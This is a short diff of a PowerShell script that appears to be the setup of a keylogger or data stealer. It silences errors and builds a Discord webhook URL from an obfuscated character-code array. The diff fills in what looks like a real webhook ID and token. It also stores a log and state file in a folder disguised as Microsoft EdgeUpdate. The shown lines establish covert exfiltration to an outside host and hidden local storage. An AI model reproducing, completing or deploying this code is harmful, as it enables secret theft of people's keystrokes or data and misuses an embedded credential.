@@ -1,6 +1,6 @@
 $ErrorActionPreference = "SilentlyContinue"
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
-$hk = $k1 + "+++++++++++++++++++++++++" + "++++++++++++++++++" + "/" + "+++++++++++++++++++++" + "++++++++++++++++++++++" + "+++++++++++++++++++"
+$hk = $k1 + "1587884" + "234859872289" + "/" + "aLoIorjoQ4d_psoINHYo" + "Dh91JljUmjnb0gN6YKq" + "cnPE3rCHULmyMv8S73FYwqEekOaxL"
 $dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.0"
 $log = "$dir\data.log"; $posF = "$dir\state.bin"
 
